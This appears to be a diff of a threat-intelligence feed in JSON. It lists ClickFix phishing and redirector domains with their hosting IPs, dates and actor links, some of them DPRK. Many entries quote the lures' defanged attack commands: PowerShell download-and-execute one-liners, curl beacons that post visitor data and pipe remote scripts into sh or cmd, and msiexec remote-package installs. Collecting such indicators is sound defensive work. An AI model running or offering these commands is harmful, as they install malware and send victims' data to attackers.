+    "tthcsslread21.cc",
+    "tlschssl22read.cc",
     "verifyidentrob01.cc",
     "govrobczxc.cc",
     "fudcomcheck.art",
     "webrtwtre22.cc",
     "webffoo002.cc",
-    "tthcsslread21.cc",
-    "tlschssl22read.cc",
     "fcdnbovres.cc"
    ]
   },
@@ -240296,131 +239756,6 @@
    ]
   },
   {
-   "indicator": "prasannatherapy.com",
-   "type": "domain",
-   "category": "clickfix",
-   "backend_for": null,
-   "campaign": null,
-   "role": "Phishing page",
-   "status": "online",
-   "first_seen": "2026-11-01",
-   "last_seen": "2026-11-26",
-   "last_online": "2026-11-28",
-   "offline_since": null,
-   "url": "https://prasannatherapy.com/",
-   "brand": null,
-   "product": null,
-   "hosting": "Hostinger",
-   "dns": "dns-parking.com",
-   "ip": "2a02:4780:44:4813:d2e9:ab0e:a52a:9026",
-   "asn": "AS47583",
-   "org": "AS-HOSTINGER Hostinger Operations UAB, LT",
-   "country": "DE",
-   "ips": [
-    {
-     "ip": "2a02:4780:44:4813:d2e9:ab0e:a52a:9026",
-     "asn": "AS47583",
-     "org": "AS-HOSTINGER Hostinger Operations UAB, LT",
-     "first_seen": "2026-11-20",
-     "last_seen": "2026-11-26"
-    },
-    {
-     "ip": "88.222.222.35",
-     "asn": "AS47583",
-     "org": "AS-HOSTINGER Hostinger International Limited, CY",
-     "first_seen": "2026-11-18",
-     "last_seen": "2026-11-19"
-    },
-    {
-     "ip": "92.113.16.255",
-     "asn": "AS47583",
-     "org": "AS-HOSTINGER Hostinger International Limited, CY",
-     "first_seen": "2026-11-02",
-     "last_seen": "2026-11-03"
-    },
-    {
-     "ip": "145.223.124.101",
-     "asn": "AS47583",
-     "org": "AS-HOSTINGER Hostinger International Limited, CY",
-     "first_seen": "2026-11-01",
-     "last_seen": "2026-11-01"
-    },
-    {
-     "ip": "2a02:4780:44:115f:3999:7cb:8bd2:5efb",
-     "asn": "AS47583",
-     "org": "AS-HOSTINGER Hostinger International Limited, CY",
-     "first_seen": "2026-11-01",
-     "last_seen": "2026-11-01"
-    },
-    {
-     "ip": "2a02:4780:84:d2a1:8466:6e58:d1ff:346f",
-     "asn": "AS47583",
-     "org": "AS-HOSTINGER Hostinger International Limited, CY",
-     "first_seen": "2026-11-01",
-     "last_seen": "2026-11-01"
-    },
-    {
-     "ip": "92.113.16.1",
-     "asn": "AS47583",
-     "org": "AS-HOSTINGER Hostinger International Limited, CY",
-     "first_seen": "2026-11-01",
-     "last_seen": "2026-11-01"
-    },
-    {
-     "ip": "92.113.16.102",
-     "asn": "AS47583",
-     "org": "AS-HOSTINGER Hostinger International Limited, CY",
-     "first_seen": "2026-11-01",
-     "last_seen": "2026-11-01"
-    },
-    {
-     "ip": "92.113.16.207",
-     "asn": "AS47583",
-     "org": "AS-HOSTINGER Hostinger International Limited, CY",
-     "first_seen": "2026-11-01",
-     "last_seen": "2026-11-01"
-    },
-    {
-     "ip": "92.113.23.237",
-     "asn": "AS47583",
-     "org": "AS-HOSTINGER Hostinger International Limited, CY",
-     "first_seen": "2026-11-01",
-     "last_seen": "2026-11-01"
-    },
-    {
-     "ip": "2a02:4780:84:eb88:9def:8c58:a371:57f9",
-     "asn": "AS47583",
-     "org": "AS-HOSTINGER Hostinger International Limited, CY",
-     "first_seen": "2026-11-01",
-     "last_seen": "2026-11-01"
-    }
-   ],
-   "hosts": [
-    {
-     "host": "prasannatherapy.com",
-     "status": "online",
-     "first_seen": "2026-11-01",
-     "last_seen": "2026-11-26"
-    }
-   ],
-   "actor": "dprk",
-   "actor_link": "linked",
-   "commands": [
-    "powershell -w h \"iex(irm 'fingerprint-veri[.]info/[id]'); Start-Sleep -Seconds 30\"; exit",
-    "curl -sL -d \"id=8b27f50b-1993-4503-a06d-[id]&location=America%2FNew_York%20%7C%20en-US&siteUrl=https%3A%2F%2Fprasannatherapy.com%2F&os=Mac%2015&lastVisitAt=2026-11-17T05%3A30%3A40.578Z&lastShellAt=2026-11-17T05%3A30%3A40.578Z\" \"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\" && curl -s 'hxxps[:]//claude-flare-verification[.]vercel[.]app/mac' -L | sh",
-    "cmd.exe /c \"curl.exe -sL -d \"\"id=c4da6f13-3746-4432-b34e-[id]\"\" -d \"\"location=America%2FNew_York%20%7C%20en-US\"\" -d \"\"siteUrl=https%3A%2F%2Fprasannatherapy.com%2F\"\" -d \"\"os=win11\"\" -d \"\"lastVisitAt=2026-11-17T05%3A25%3A11.278Z\"\" -d \"\"lastShellAt=2026-11-17T05%3A25%3A11.278Z\"\" \"\"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\"\" & curl.exe -s hxxps[:]//claude-flare-verification[.]vercel[.]app/win -L | cmd\""
-   ],
-   "connects_to": [
-    "fingerprint-veri.info"
-   ],
-   "lure_from": [
-    "codes.browse-cdn.beer",
-    "ncheck-brows.beer",
-    "browse-nnccodes.beer",
-    "browse-cloud.codes"
-   ]
-  },
-  {
    "indicator": "prashenterprises.com",
    "type": "domain",
    "category": "clickfix",
@@ -240595,8 +239930,8 @@
    "actor_link": "linked",
    "commands": [
     "powershell -w h \"iex(irm 'fingerprint-veri[.]info/[id]'); Start-Sleep -Seconds 30\"; exit",
-    "curl -sL -d \"id=2c895e9c-f5a4-45b1-b43d-[id]&location=America%2FNew_York%20%7C%20en-US&siteUrl=https%3A%2F%2Fprashenterprises.com%2F&os=Mac%2015&lastVisitAt=2026-11-22T12%3A42%3A10.796Z&lastShellAt=2026-11-22T12%3A42%3A10.796Z\" \"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\" && curl -s 'hxxps[:]//script-six-tawny[.]vercel[.]app/mac' -L | sh",
-    "cmd.exe /c \"curl.exe -sL -d \"\"id=cda7294f-fbc6-4c2e-945f-[id]\"\" -d \"\"location=America%2FNew_York%20%7C%20en-US\"\" -d \"\"siteUrl=https%3A%2F%2Fprashenterprises.com%2F\"\" -d \"\"os=win11\"\" -d \"\"lastVisitAt=2026-11-22T12%3A38%3A37.268Z\"\" -d \"\"lastShellAt=2026-11-22T12%3A38%3A37.268Z\"\" \"\"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\"\" & curl.exe -fsSL hxxps[:]//script-six-tawny[.]vercel[.]app/win | cmd\""
+    "curl -sL -d \"id=f5ad4da4-d39e-4069-a833-[id]&location=America%2FNew_York%20%7C%20en-US&siteUrl=https%3A%2F%2Fprashenterprises.com%2F&os=Mac%2015&lastVisitAt=2026-11-28T15%3A56%3A35.068Z&lastShellAt=2026-11-28T15%3A56%3A35.068Z\" \"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\" && curl -s 'hxxps[:]//script-six-tawny[.]vercel[.]app/mac' -L | sh",
+    "cmd.exe /c \"curl.exe -sL -d \"\"id=cbc2a0e1-3c48-4304-b647-[id]\"\" -d \"\"location=America%2FNew_York%20%7C%20en-US\"\" -d \"\"siteUrl=https%3A%2F%2Fprashenterprises.com%2F\"\" -d \"\"os=win11\"\" -d \"\"lastVisitAt=2026-11-28T15%3A41%3A36.830Z\"\" -d \"\"lastShellAt=2026-11-28T15%3A41%3A36.830Z\"\" \"\"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\"\" & curl.exe -fsSL hxxps[:]//script-six-tawny[.]vercel[.]app/win | cmd\""
    ],
    "connects_to": [
     "fingerprint-veri.info"
@@ -240606,6 +239941,7 @@
     "browse-nnccodes.beer",
     "browse-cloud.codes",
     "img-codes-cloude.info",
+    "codes-veri.beer",
     "ncheck-brows.beer"
    ]
   },
@@ -250548,11 +249884,11 @@
    "lure_from": [
     "fudcomcheck.art",
     "fcdnbovres.cc",
+    "tthcsslread21.cc",
+    "tlschssl22read.cc",
     "govrobczxc.cc",
     "webrtwtre22.cc",
-    "webffoo002.cc",
-    "tthcsslread21.cc",
-    "tlschssl22read.cc"
+    "webffoo002.cc"
    ]
   },
   {
@@ -261496,15 +260832,16 @@
    "actor": "dprk",
    "actor_link": "linked",
    "commands": [
-    "curl -sL -d \"id=b2fb0688-f7f4-422d-9f52-[id]&location=America%2FNew_York%20%7C%20en-US&siteUrl=https%3A%2F%2Fryangarnish.com%2F&os=Mac%2015&lastVisitAt=2026-11-22T14%3A59%3A12.949Z&lastShellAt=2026-11-22T14%3A59%3A12.949Z\" \"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\" && curl -s 'hxxps[:]//script-six-tawny[.]vercel[.]app/mac' -L | sh",
     "powershell -w h \"iex(irm 'fingerprint-veri[.]info/[id]'); Start-Sleep -Seconds 30\"; exit",
-    "cmd.exe /c \"curl.exe -sL -d \"\"id=6b7d8129-f157-4425-bd23-[id]\"\" -d \"\"location=America%2FNew_York%20%7C%20en-US\"\" -d \"\"siteUrl=https%3A%2F%2Fryangarnish.com%2F\"\" -d \"\"os=win11\"\" -d \"\"lastVisitAt=2026-11-22T14%3A54%3A55.577Z\"\" -d \"\"lastShellAt=2026-11-22T14%3A54%3A55.577Z\"\" \"\"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\"\" & curl.exe -fsSL hxxps[:]//script-six-tawny[.]vercel[.]app/win | cmd\""
+    "curl -sL -d \"id=e6fe6326-a43d-41bf-82b2-[id]&location=America%2FNew_York%20%7C%20en-US&siteUrl=https%3A%2F%2Fryangarnish.com%2F&os=Mac%2015&lastVisitAt=2026-11-28T15%3A57%3A11.611Z&lastShellAt=2026-11-28T15%3A57%3A11.611Z\" \"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\" && curl -s 'hxxps[:]//script-six-tawny[.]vercel[.]app/mac' -L | sh",
+    "cmd.exe /c \"curl.exe -sL -d \"\"id=944d15b3-8811-47da-a21c-[id]\"\" -d \"\"location=America%2FNew_York%20%7C%20en-US\"\" -d \"\"siteUrl=https%3A%2F%2Fryangarnish.com%2F\"\" -d \"\"os=win11\"\" -d \"\"lastVisitAt=2026-11-28T15%3A50%3A40.605Z\"\" -d \"\"lastShellAt=2026-11-28T15%3A50%3A40.605Z\"\" \"\"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\"\" & curl.exe -fsSL hxxps[:]//script-six-tawny[.]vercel[.]app/win | cmd\""
    ],
    "connects_to": [
     "fingerprint-veri.info"
    ],
    "lure_from": [
-    "img-codes-cloude.info"
+    "img-codes-cloude.info",
+    "codes-veri.beer"
    ]
   },
   {
@@ -270320,13 +269657,13 @@
    ],
    "lure_from": [
     "fudcomcheck.art",
+    "tthcsslread21.cc",
+    "tlschssl22read.cc",
     "fcdnbovres.cc",
     "webrtwtre22.cc",
     "webffoo002.cc",
     "ubbrobccheck20.cc",
-    "govrobczxc.cc",
-    "tthcsslread21.cc",
-    "tlschssl22read.cc"
+    "govrobczxc.cc"
    ]
   },
   {
@@ -276221,7 +275558,7 @@
    "role": "Phishing page",
    "status": "online",
    "first_seen": "2026-10-26",
-   "last_seen": "2026-11-27",
+   "last_seen": "2026-11-28",
    "last_online": "2026-11-28",
    "offline_since": null,
    "url": "https://simple-tech-it.com/",
@@ -276239,7 +275576,7 @@
      "asn": "AS47583",
      "org": "AS-HOSTINGER Hostinger International Limited, CY",
      "first_seen": "2026-10-26",
-     "last_seen": "2026-11-27"
+     "last_seen": "2026-11-28"
     }
    ],
    "hosts": [
@@ -276247,7 +275584,7 @@
      "host": "simple-tech-it.com",
      "status": "online",
      "first_seen": "2026-10-26",
-     "last_seen": "2026-11-27"
+     "last_seen": "2026-11-28"
     }
    ],
    "actor": null,
@@ -282222,23 +281559,23 @@
    "product": null,
    "hosting": "Cloudflare (proxied)",
    "dns": "Cloudflare",
-   "ip": "104.21.50.169",
+   "ip": "172.67.164.103",
    "asn": "AS13335",
    "org": "CLOUDFLARENET - Cloudflare, Inc., US",
    "country": null,
    "ips": [
     {
-     "ip": "104.21.50.169",
-     "asn": "AS13335",
-     "org": "CLOUDFLARENET - Cloudflare, Inc., US",
-     "first_seen": "2026-11-26",
-     "last_seen": "2026-11-28"
-    },
-    {
      "ip": "172.67.164.103",
      "asn": "AS13335",
      "org": "CLOUDFLARENET - Cloudflare, Inc., US",
      "first_seen": "2026-11-25",
+     "last_seen": "2026-11-28"
+    },
+    {
+     "ip": "104.21.50.169",
+     "asn": "AS13335",
+     "org": "CLOUDFLARENET - Cloudflare, Inc., US",
+     "first_seen": "2026-11-26",
      "last_seen": "2026-11-28"
     }
    ],
@@ -283140,23 +282477,23 @@
    "product": null,
    "hosting": "Cloudflare (proxied)",
    "dns": "Cloudflare",
-   "ip": "188.114.96.3",
+   "ip": "188.114.97.3",
    "asn": "AS13335",
    "org": "CLOUDFLARENET - Cloudflare, Inc., US",
    "country": null,
    "ips": [
     {
-     "ip": "188.114.96.3",
-     "asn": "AS13335",
-     "org": "CLOUDFLARENET - Cloudflare, Inc., US",
-     "first_seen": "2026-11-25",
-     "last_seen": "2026-11-28"
-    },
-    {
      "ip": "188.114.97.3",
      "asn": "AS13335",
      "org": "CLOUDFLARENET - Cloudflare, Inc., US",
      "first_seen": "2026-11-17",
+     "last_seen": "2026-11-28"
+    },
+    {
+     "ip": "188.114.96.3",
+     "asn": "AS13335",
+     "org": "CLOUDFLARENET - Cloudflare, Inc., US",
+     "first_seen": "2026-11-25",
      "last_seen": "2026-11-28"
     }
    ],
@@ -284077,88 +283414,6 @@
    ],
    "lure_from": [
     "interseq.at"
-   ]
-  },
-  {
-   "indicator": "southwestsocialservicesinc.com",
-   "type": "domain",
-   "category": "clickfix",
-   "backend_for": null,
-   "campaign": null,
-   "role": "Phishing page",
-   "status": "online",
-   "first_seen": "2026-11-08",
-   "last_seen": "2026-11-18",
-   "last_online": "2026-11-28",
-   "offline_since": null,
-   "url": "https://southwestsocialservicesinc.com/",
-   "brand": null,
-   "product": null,
-   "hosting": "Hostinger",
-   "dns": "dns-parking.com",
-   "ip": "92.113.23.197",
-   "asn": "AS47583",
-   "org": "AS-HOSTINGER Hostinger International Limited, CY",
-   "country": "DE",
-   "ips": [
-    {
-     "ip": "92.113.23.197",
-     "asn": "AS47583",
-     "org": "AS-HOSTINGER Hostinger International Limited, CY",
-     "first_seen": "2026-11-17",
-     "last_seen": "2026-11-18"
-    },
-    {
-     "ip": "2a02:4780:44:50b6:2878:aa9:cbcc:7bc",
-     "asn": "AS47583",
-     "org": "AS-HOSTINGER Hostinger International Limited, CY",
-     "first_seen": "2026-11-16",
-     "last_seen": "2026-11-18"
-    },
-    {
-     "ip": "2.57.91.69",
-     "asn": "AS47583",
-     "org": "AS-HOSTINGER Hostinger International Limited, CY",
-     "first_seen": "2026-11-13",
-     "last_seen": "2026-11-16"
-    },
-    {
-     "ip": "88.222.222.224",
-     "asn": "AS47583",
-     "org": "AS-HOSTINGER Hostinger International Limited, CY",
-     "first_seen": "2026-11-12",
-     "last_seen": "2026-11-15"
-    },
-    {
-     "ip": "92.113.23.173",
-     "asn": "AS47583",
-     "org": "AS-HOSTINGER Hostinger International Limited, CY",
-     "first_seen": "2026-11-08",
-     "last_seen": "2026-11-15"
-    }
-   ],
-   "hosts": [
-    {
-     "host": "southwestsocialservicesinc.com",
-     "status": "online",
-     "first_seen": "2026-11-08",
-     "last_seen": "2026-11-18"
-    }
-   ],
-   "actor": "dprk",
-   "actor_link": "linked",
-   "commands": [
-    "powershell -w h \"iex(irm 'fingerprint-veri[.]info/[id]'); Start-Sleep -Seconds 30\"; exit",
-    "curl -sL -d \"id=98bc0e11-1b83-4e23-8767-[id]&location=America%2FNew_York%20%7C%20en-US&siteUrl=https%3A%2F%2Fsouthwestsocialservicesinc.com%2F&os=Mac%2015&lastVisitAt=2026-11-17T08%3A37%3A25.390Z&lastShellAt=2026-11-17T08%3A37%3A25.390Z\" \"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\" && curl -s 'hxxps[:]//claude-flare-verification[.]vercel[.]app/mac' -L | sh",
-    "cmd.exe /c \"curl.exe -sL -d \"\"id=17061664-dfad-4009-babc-[id]\"\" -d \"\"location=America%2FNew_York%20%7C%20en-US\"\" -d \"\"siteUrl=https%3A%2F%2Fsouthwestsocialservicesinc.com%2F\"\" -d \"\"os=win11\"\" -d \"\"lastVisitAt=2026-11-17T08%3A33%3A46.291Z\"\" -d \"\"lastShellAt=2026-11-17T08%3A33%3A46.291Z\"\" \"\"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\"\" & curl.exe -s hxxps[:]//claude-flare-verification[.]vercel[.]app/win -L | cmd\""
-   ],
-   "connects_to": [
-    "fingerprint-veri.info"
-   ],
-   "lure_from": [
-    "codes.browse-cdn.beer",
-    "browse-nnccodes.beer",
-    "browse-cloud.codes"
    ]
   },
   {
@@ -289818,7 +289073,7 @@
    "role": "Phishing page",
    "status": "offline",
    "first_seen": "2026-11-21",
-   "last_seen": "2026-11-27",
+   "last_seen": "2026-11-28",
    "last_online": "2026-11-24",
    "offline_since": "2026-11-24",
    "url": "https://student-accommodation-lausanne.ch/",
@@ -289836,7 +289091,7 @@
      "asn": "AS29222",
      "org": "Infomaniak-AS Infomaniak Network SA, CH",
      "first_seen": "2026-11-21",
-     "last_seen": "2026-11-27"
+     "last_seen": "2026-11-28"
     }
    ],
    "hosts": [
@@ -289844,7 +289099,7 @@
      "host": "student-accommodation-lausanne.ch",
      "status": "offline",
      "first_seen": "2026-11-21",
-     "last_seen": "2026-11-27"
+     "last_seen": "2026-11-28"
     }
    ],
    "actor": null,
@@ -290914,7 +290169,8 @@
     "interseq.at",
     "browse-nnccodes.beer",
     "browse-cloud.codes",
-    "img-codes-cloude.info"
+    "img-codes-cloude.info",
+    "codes-veri.beer"
    ]
   },
   {
@@ -293133,118 +292389,6 @@
    ]
   },
   {
-   "indicator": "surgibroinstruments.com",
-   "type": "domain",
-   "category": "clickfix",
-   "backend_for": null,
-   "campaign": null,
-   "role": "Phishing page",
-   "status": "online",
-   "first_seen": "2026-10-31",
-   "last_seen": "2026-11-03",
-   "last_online": "2026-11-28",
-   "offline_since": null,
-   "url": "https://surgibroinstruments.com/",
-   "brand": null,
-   "product": null,
-   "hosting": "Hostinger",
-   "dns": "dns-parking.com",
-   "ip": "92.113.23.59",
-   "asn": "AS47583",
-   "org": "AS-HOSTINGER Hostinger International Limited, CY",
-   "country": "DE",
-   "ips": [
-    {
-     "ip": "92.113.23.59",
-     "asn": "AS47583",
-     "org": "AS-HOSTINGER Hostinger International Limited, CY",
-     "first_seen": "2026-11-02",
-     "last_seen": "2026-11-03"
-    },
-    {
-     "ip": "147.79.72.130",
-     "asn": "AS47583",
-     "org": "AS-HOSTINGER Hostinger International Limited, CY",
-     "first_seen": "2026-11-01",
-     "last_seen": "2026-11-01"
-    },
-    {
-     "ip": "2a02:4780:42:a624:304:3d9f:135d:f067",
-     "asn": "AS47583",
-     "org": "AS-HOSTINGER Hostinger International Limited, CY",
-     "first_seen": "2026-11-01",
-     "last_seen": "2026-11-01"
-    },
-    {
-     "ip": "2a02:4780:84:9a85:3c2f:9c7f:f97d:f0ae",
-     "asn": "AS47583",
-     "org": "AS-HOSTINGER Hostinger International Limited, CY",
-     "first_seen": "2026-11-01",
-     "last_seen": "2026-11-01"
-    },
-    {
-     "ip": "2a02:4780:84:c4c4:88a6:91ba:d962:a044",
-     "asn": "AS47583",
-     "org": "AS-HOSTINGER Hostinger International Limited, CY",
-     "first_seen": "2026-10-31",
-     "last_seen": "2026-11-01"
-    },
-    {
-     "ip": "2a02:4780:84:db3a:cf9:5e79:7da:6fa3",
-     "asn": "AS47583",
-     "org": "AS-HOSTINGER Hostinger International Limited, CY",
-     "first_seen": "2026-10-31",
-     "last_seen": "2026-11-01"
-    },
-    {
-     "ip": "88.222.222.96",
-     "asn": "AS47583",
-     "org": "AS-HOSTINGER Hostinger International Limited, CY",
-     "first_seen": "2026-11-01",
-     "last_seen": "2026-11-01"
-    },
-    {
-     "ip": "2a02:4780:42:f035:196d:a4e7:59d8:59f3",
-     "asn": "AS47583",
-     "org": "AS-HOSTINGER Hostinger International Limited, CY",
-     "first_seen": "2026-10-31",
-     "last_seen": "2026-11-01"
-    },
-    {
-     "ip": "2a02:4780:84:1b6e:519f:5a4f:a007:759b",
-     "asn": "AS47583",
-     "org": "AS-HOSTINGER Hostinger International Limited, CY",
-     "first_seen": "2026-10-31",
-     "last_seen": "2026-11-01"
-    }
-   ],
-   "hosts": [
-    {
-     "host": "surgibroinstruments.com",
-     "status": "online",
-     "first_seen": "2026-10-31",
-     "last_seen": "2026-11-03"
-    }
-   ],
-   "actor": null,
-   "actor_link": null,
-   "commands": [
-    "irm hxxps[:]//verifyidentrob01[.]cc/cdn/sync/traffic?r=073b|iex",
-    "<span style=\"white-space:pre\">irm hxxps[:]//verifyidentrob01[.]cc/cdn/sync/traffic?r=073b|iex</span>",
-    "irm hxxps[:]//ubbrobccheck20[.]cc/cdn/sync/traffic?r=e6b5|iex"
-   ],
-   "connects_to": [
-    "verifyidentrob01.cc",
-    "ubbrobccheck20.cc"
-   ],
-   "lure_from": [
-    "fudcomcheck.art",
-    "fcdnbovres.cc",
-    "checkogosdfg33.cc",
-    "govrobczxc.cc"
-   ]
-  },
-  {
    "indicator": "surveillancetechsolution.com",
    "type": "domain",
    "category": "clickfix",
@@ -293945,56 +293089,6 @@
    "connects_to": [
     "lepafonso.bz",
     "hagosuro.lc"
-   ],
-   "lure_from": [
-    "interseq.at"
-   ]
-  },
-  {
-   "indicator": "swarnbhoomitimes.com",
-   "type": "domain",
-   "category": "clickfix",
-   "backend_for": null,
-   "campaign": null,
-   "role": "Redirector",
-   "status": "online",
-   "first_seen": "2026-11-15",
-   "last_seen": "2026-11-16",
-   "last_online": "2026-11-28",
-   "offline_since": null,
-   "url": "https://swarnbhoomitimes.com/",
-   "brand": null,
-   "product": null,
-   "hosting": "Hostinger",
-   "dns": "GoDaddy",
-   "ip": "200.141.10.129",
-   "asn": "AS47583",
-   "org": "AS-HOSTINGER Hostinger International Limited, CY",
-   "country": "IN",
-   "ips": [
-    {
-     "ip": "200.141.10.129",
-     "asn": "AS47583",
-     "org": "AS-HOSTINGER Hostinger International Limited, CY",
-     "first_seen": "2026-11-15",
-     "last_seen": "2026-11-16"
-    }
-   ],
-   "hosts": [
-    {
-     "host": "swarnbhoomitimes.com",
-     "status": "online",
-     "first_seen": "2026-11-15",
-     "last_seen": "2026-11-16"
-    }
-   ],
-   "actor": null,
-   "actor_link": null,
-   "commands": [
-    "(irm 'hxxps[:]//github[.]pw/8pchkbdes5/[id]')|iex"
-   ],
-   "connects_to": [
-    "github.pw"
    ],
    "lure_from": [
     "interseq.at"
@@ -295050,9 +294144,11 @@
    "actor": null,
    "actor_link": null,
    "commands": [
+    "mSIEXeC.exe /package http:\\/oznet.cfd\\d6zl2pq /Q S1=\"𝝩​𝝜​𝝚𝝡𝝚 𝝩𝝞​𝝡​𝝚 𝝦​𝗥𝝚𝗦​𝗦 𝝚​𝝢𝝩𝝚​𝗥 \"",
     "msIEXeC.exe /package http:\\/dslkf.cfd 7ybeeo /Q S1=\"𝗩​𝝞𝝩𝝖​𝗟 𝗖​𝗟​𝝞𝝦 𝝦​𝗥𝝚​𝗦𝗦 𝝚​𝝢𝝩​𝝚𝗥 \""
    ],
    "connects_to": [
+    "oznet.cfd",
     "dslkf.cfd"
    ],
    "lure_from": [
@@ -298771,8 +297867,8 @@
    "actor_link": "linked",
    "commands": [
     "powershell -w h \"iex(irm 'fingerprint-veri[.]info/[id]'); Start-Sleep -Seconds 30\"; exit",
-    "cmd.exe /c \"curl.exe -sL -d \"\"id=8ff4317d-7d42-445f-b53f-[id]\"\" -d \"\"location=America%2FNew_York%20%7C%20en-US\"\" -d \"\"siteUrl=https%3A%2F%2Ftccgcc.com%2F\"\" -d \"\"os=win11\"\" -d \"\"lastVisitAt=2026-11-28T15%3A05%3A34.770Z\"\" -d \"\"lastShellAt=2026-11-28T15%3A05%3A34.770Z\"\" \"\"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\"\" & curl.exe -s hxxps[:]//claude-flare-verification[.]vercel[.]app/win -L | cmd\"",
-    "curl -sL -d \"id=f2fe0720-2833-4dbc-b5a8-[id]&location=America%2FNew_York%20%7C%20en-US&siteUrl=https%3A%2F%2Ftccgcc.com%2F&os=Mac%2015&lastVisitAt=2026-11-20T17%3A14%3A15.621Z&lastShellAt=2026-11-20T17%3A14%3A15.621Z\" \"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\" && curl -s 'hxxps[:]//claude-flare-verification[.]vercel[.]app/mac' -L | sh"
+    "curl -sL -d \"id=d2acea65-a94f-49e4-9861-[id]&location=America%2FNew_York%20%7C%20en-US&siteUrl=https%3A%2F%2Ftccgcc.com%2F&os=Mac%2015&lastVisitAt=2026-11-28T15%3A27%3A29.542Z&lastShellAt=2026-11-28T15%3A27%3A29.542Z\" \"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\" && curl -s 'hxxps[:]//claude-flare-verification[.]vercel[.]app/mac' -L | sh",
+    "cmd.exe /c \"curl.exe -sL -d \"\"id=8ff4317d-7d42-445f-b53f-[id]\"\" -d \"\"location=America%2FNew_York%20%7C%20en-US\"\" -d \"\"siteUrl=https%3A%2F%2Ftccgcc.com%2F\"\" -d \"\"os=win11\"\" -d \"\"lastVisitAt=2026-11-28T15%3A05%3A34.770Z\"\" -d \"\"lastShellAt=2026-11-28T15%3A05%3A34.770Z\"\" \"\"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\"\" & curl.exe -s hxxps[:]//claude-flare-verification[.]vercel[.]app/win -L | cmd\""
    ],
    "connects_to": [
     "fingerprint-veri.info"
@@ -304266,63 +303362,6 @@
    "lure_from": []
   },
   {
-   "indicator": "theheavensolution.com",
-   "type": "domain",
-   "category": "clickfix",
-   "backend_for": null,
-   "campaign": null,
-   "role": "Redirector",
-   "status": "online",
-   "first_seen": "2026-10-21",
-   "last_seen": "2026-10-22",
-   "last_online": "2026-11-28",
-   "offline_since": null,
-   "url": "https://theheavensolution.com/",
-   "brand": null,
-   "product": null,
-   "hosting": "Hostinger",
-   "dns": "dns-parking.com",
-   "ip": "2a02:4780:5c:2232:0:1cd1:63a8:2",
-   "asn": "AS47583",
-   "org": "AS-HOSTINGER Hostinger International Limited, CY",
-   "country": "MY",
-   "ips": [
-    {
-     "ip": "2a02:4780:5c:2232:0:1cd1:63a8:2",
-     "asn": "AS47583",
-     "org": "AS-HOSTINGER Hostinger International Limited, CY",
-     "first_seen": "2026-10-21",
-     "last_seen": "2026-10-22"
-    },
-    {
-     "ip": "145.79.30.15",
-     "asn": "AS47583",
-     "org": "AS-HOSTINGER Hostinger International Limited, CY",
-     "first_seen": "2026-10-21",
-     "last_seen": "2026-10-21"
-    }
-   ],
-   "hosts": [
-    {
-     "host": "theheavensolution.com",
-     "status": "online",
-     "first_seen": "2026-10-21",
-     "last_seen": "2026-10-22"
-    }
-   ],
-   "actor": null,
-   "actor_link": null,
-   "commands": [
-    "(irm 'hxxps[:]//t-trustrest[.]com/govnologi/[id]' -UserAgent 'WUA/[id]' -Headers @{'X-WUA'='[id]'} -TimeoutSec 45)|iex"
-   ],
-   "connects_to": [
-    "t-trustrest.com"
-   ],
-   "lure_from": [
-    "interseq.at"
-   ]
-  },
-  {
    "indicator": "theherbalvibe.com",
    "type": "domain",
    "category": "clickfix",
@@ -304659,7 +303698,7 @@
    "role": "Phishing page",
    "status": "online",
    "first_seen": "2026-11-02",
-   "last_seen": "2026-11-27",
+   "last_seen": "2026-11-28",
    "last_online": "2026-11-28",
    "offline_since": null,
    "url": "https://theliverfoundation.org/",
@@ -304677,7 +303716,7 @@
      "asn": "AS24940",
      "org": "HETZNER-AS Hetzner Online GmbH, DE",
      "first_seen": "2026-11-02",
-     "last_seen": "2026-11-27"
+     "last_seen": "2026-11-28"
     }
    ],
    "hosts": [
@@ -304685,7 +303724,7 @@
      "host": "theliverfoundation.org",
      "status": "online",
      "first_seen": "2026-11-02",
-     "last_seen": "2026-11-27"
+     "last_seen": "2026-11-28"
     }
    ],
    "actor": null,
@@ -305237,16 +304276,16 @@
    "actor_link": "linked",
    "commands": [
     "powershell -w h \"iex(irm 'fingerprint-veri[.]info/[id]'); Start-Sleep -Seconds 30\"; exit",
-    "cmd.exe /c \"curl.exe -sL -d \"\"id=8852ad9e-928a-46ed-9f12-[id]\"\" -d \"\"location=America%2FNew_York%20%7C%20en-US\"\" -d \"\"siteUrl=https%3A%2F%2Fthenextrightmovenow.com%2F\"\" -d \"\"os=win11\"\" -d \"\"lastVisitAt=2026-11-28T15%3A02%3A40.612Z\"\" -d \"\"lastShellAt=2026-11-28T15%3A02%3A40.612Z\"\" \"\"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\"\" & curl.exe -fsSL hxxps[:]//script-six-tawny[.]vercel[.]app/win | cmd\"",
-    "curl -sL -d \"id=abbaf71e-fe49-4aed-844a-[id]&location=America%2FNew_York%20%7C%20en-US&siteUrl=https%3A%2F%2Fthenextrightmovenow.com%2F&os=Mac%2015&lastVisitAt=2026-11-21T07%3A24%3A13.012Z&lastShellAt=2026-11-21T07%3A24%3A13.012Z\" \"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\" && curl -s 'hxxps[:]//script-six-tawny[.]vercel[.]app/mac' -L | sh"
